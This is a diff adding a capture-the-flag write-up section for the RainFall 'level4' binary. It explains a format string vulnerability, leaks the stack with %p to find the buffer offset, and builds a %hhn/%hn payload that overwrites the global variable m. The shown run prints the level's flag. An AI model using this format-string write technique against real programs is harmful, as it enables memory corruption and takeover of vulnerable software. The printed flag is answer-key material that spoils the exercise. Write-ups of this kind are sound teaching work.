@@ -67,3 +67,26 @@ void main(void)
 }
 ```
 
+Similar to last level, we have a format string vulnerability here, this time the location of the format buffer on the stack is different because our print is in different function. But we can easily find out where our buffer is on stack easily by reading the stack.
+
+```shell
+level4@RainFall:~$ ./level4
+AAAA%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p
+AAAA0xb7ff26b0.0xbffff784.0xb7fd0ff4.(nil).(nil).0xbffff748.0x804848d.0xbffff540.0x200.0xb7fd1ac0.0xb7ff37d0.0x41414141.0x252e7025.0x70252e70.0x2e70252e.0x252e7025.0x70252e70.0x2e70252e.0x252e7025.0x70252e70
+```
+
+As you can see, our buffer is at the 12th address on the stack. So now we need to write the value `0x1025544` to the global variable `m`, but the value is too big to write it in one go, so we need to split up, so we can write `0x44` in the 1st byte of the variable, `0x55` on the 2nd byte and `0x102` on the last 2 bytes. To do so we can use the length specifier together with `%n` so we can write 1 or 2 bytes at a time.
+
+Our global variable `m` address is at `0x08049810`. With this we can build our payload.
+
+```python
+python -c 'print "\x10\x98\x04\x08" + "\x11\x98\x04\x08" + "\x12\x98\x04\x08" + "A"*56 + "%12$hhn" + "A"*17 + "%13$hhn" + "A"*173 + "%14$hn"'
+```
+
+Let's run it
+
+```shell
+level4@RainFall:~$ cat /tmp/payload - | ./level4
+���AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+0f99ba5e9c446258a69b290407a6c60859e9c2d25b26575cafc9ae6d75e9456a
+```
